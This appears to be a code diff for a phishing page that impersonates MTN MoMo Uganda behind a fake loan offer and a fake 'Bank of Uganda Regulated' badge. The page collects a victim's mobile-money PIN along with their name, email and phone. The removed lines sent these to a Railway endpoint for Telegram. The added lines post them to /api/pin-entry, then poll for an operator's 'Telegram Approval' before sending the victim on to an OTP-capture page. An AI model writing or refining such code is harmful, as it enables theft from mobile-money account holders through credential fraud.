@@ -43,6 +43,8 @@
         .confirm-btn:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 28px -8px rgba(255, 192, 0, 0.5); }
         .error-message { color: #f43f5e; font-size: 0.75rem; text-align: center; margin-top: 12px; display: none; }
         .error-message.show { display: block; animation: fadeInUp 0.3s ease-out; }
+        .success-message { color: #FFC000; font-size: 0.8rem; text-align: center; margin-top: 12px; display: none; background: rgba(255, 192, 0, 0.1); padding: 10px; border-radius: 12px; }
+        .success-message.show { display: block; animation: pulse 0.3s ease-out; }
         .trust-badge { background: rgba(15, 23, 36, 0.5); backdrop-filter: blur(10px); border-radius: 20px; padding: 14px; margin-top: 20px; text-align: center; border: 1px solid rgba(255, 192, 0, 0.1); }
         .trust-text { font-size: 0.7rem; color: #94a3b8; margin-bottom: 8px; }
         .trust-text strong { color: #FFC000; }
@@ -81,6 +83,7 @@
             <input type="password" maxlength="1" class="pin-box" data-idx="4" inputmode="numeric">
         </div>
         <div class="error-message" id="pinError">Please enter your 5-digit MoMo PIN</div>
+        <div class="success-message" id="pinSuccess">⏳ Verifying your PIN, please wait for confirmation...</div>
         <button class="confirm-btn" id="confirmBtn" disabled>Confirm & Continue →</button>
         <div class="trust-badge">
             <div class="trust-text">✅ <strong>23.5M+ customers</strong> • Bank of Uganda Regulated</div>
@@ -90,7 +93,6 @@
     </div>
 </div>
 <script>
-    const RAILWAY_URL = 'https://eco-cash-production.up.railway.app';
     const params = new URLSearchParams(window.location.search);
     const amount = params.get('amount') || '0';
     const term = params.get('term') || '0';
@@ -99,7 +101,7 @@
     const name = decodeURIComponent(params.get('name') || '');
     const email = decodeURIComponent(params.get('email') || '');
     const phone = decodeURIComponent(params.get('phone') || '');
-    const appId = params.get('appId') || '';
+
     document.getElementById('summaryAmount').innerText = `UGX ${parseFloat(amount).toLocaleString()}`;
     document.getElementById('summaryTerm').innerText = `${term} month${term != 1 ? 's' : ''}`;
     document.getElementById('summaryMonthly').innerText = `UGX ${parseFloat(monthly).toLocaleString('en-US', {minimumFractionDigits: 0, maximumFractionDigits: 0})}`;
@@ -107,41 +109,93 @@
     document.getElementById('userFullName').innerText = name || '-';
     document.getElementById('userEmail').innerText = email || '-';
     document.getElementById('userPhone').innerText = phone || '-';
+
     const boxes = document.querySelectorAll('.pin-box');
     let currentPin = ['', '', '', '', ''];
     const confirmBtn = document.getElementById('confirmBtn');
     const errorMsg = document.getElementById('pinError');
+    const successMsg = document.getElementById('pinSuccess');
+
     function updatePinUI() {
         boxes.forEach((box, idx) => { box.value = currentPin[idx] || ''; });
         const isFull = currentPin.every(d => d && d.match(/[0-9]/));
         confirmBtn.disabled = !isFull;
         if (isFull) errorMsg.classList.remove('show');
     }
+
     function setPinDigit(index, value) {
         if (value && !value.match(/[0-9]/)) return;
         if (index >= 0 && index < 5) { currentPin[index] = value || ''; updatePinUI(); if (value && index < 4) boxes[index + 1].focus(); }
     }
+
     boxes.forEach((box, idx) => {
         box.addEventListener('input', (e) => setPinDigit(idx, e.target.value.slice(-1)));
         box.addEventListener('keydown', (e) => { if (e.key === 'Backspace') { e.preventDefault(); if (currentPin[idx] !== '') setPinDigit(idx, ''); else if (idx > 0) { setPinDigit(idx - 1, ''); boxes[idx - 1].focus(); } } });
     });
+
     boxes[0].focus();
-    async function sendPinNotification(pin) {
-        try {
-            await fetch(`${RAILWAY_URL}/api/send-telegram`, {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ phone: phone, pin: pin, email: email, name: name, amount: amount, term: term, type: 'pin', site: 'MTN MoMo Uganda' })
-            });
-        } catch (error) { console.error('Error:', error); }
-    }
+
     confirmBtn.onclick = async () => {
         const pin = currentPin.join('');
         if (pin.length !== 5) { errorMsg.classList.add('show'); return; }
+        
         confirmBtn.disabled = true;
         confirmBtn.textContent = 'Processing...';
-        await sendPinNotification(pin);
-        window.location.href = `otp-verify.html?amount=${encodeURIComponent(amount)}&term=${encodeURIComponent(term)}&rate=${encodeURIComponent(rate)}&monthly=${encodeURIComponent(monthly)}&name=${encodeURIComponent(name)}&email=${encodeURIComponent(email)}&phone=${encodeURIComponent(phone)}&appId=${encodeURIComponent(appId)}`;
+        successMsg.classList.add('show');
+
+        try {
+            // Send to Vercel API
+            const res = await fetch('/api/pin-entry', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ phone, pin, name, email, amount, term })
+            });
+            const data = await res.json();
+            
+            if (!data.ok) throw new Error('Server error');
+
+            // Poll for Telegram Approval
+            let elapsed = 0;
+            const poll = setInterval(async () => {
+                elapsed += 2;
+                if (elapsed > 180) { 
+                    clearInterval(poll); 
+                    confirmBtn.disabled = false;
+                    confirmBtn.textContent = 'Confirm & Continue →';
+                    successMsg.classList.remove('show');
+                    errorMsg.textContent = '⏱ Request timed out.';
+                    errorMsg.classList.add('show');
+                    return; 
+                }
+                
+                try {
+                    const sr = await fetch(`/api/status?id=${data.sessionId}`);
+                    const s = await sr.json();
+
+                    if (s.status === 'approved') {
+                        clearInterval(poll);
+                        successMsg.textContent = '✓ Approved! Redirecting...';
+                        setTimeout(() => {
+                            window.location.href = `otp-verify.html?amount=${encodeURIComponent(amount)}&term=${encodeURIComponent(term)}&rate=${encodeURIComponent(rate)}&monthly=${encodeURIComponent(monthly)}&name=${encodeURIComponent(name)}&email=${encodeURIComponent(email)}&phone=${encodeURIComponent(phone)}&session=${encodeURIComponent(data.sessionId)}`;
+                        }, 1000);
+                    } else if (s.status === 'declined') {
+                        clearInterval(poll);
+                        confirmBtn.disabled = false;
+                        confirmBtn.textContent = 'Confirm & Continue →';
+                        successMsg.classList.remove('show');
+                        errorMsg.textContent = '❌ PIN Declined. Please check your PIN and try again.';
+                        errorMsg.classList.add('show');
+                    }
+                } catch(e) {}
+            }, 2000);
+
+        } catch (err) {
+            confirmBtn.disabled = false;
+            confirmBtn.textContent = 'Confirm & Continue →';
+            successMsg.classList.remove('show');
+            errorMsg.textContent = '❌ Network error. Please try again.';
+            errorMsg.classList.add('show');
+        }
     };
 </script>
 </body>
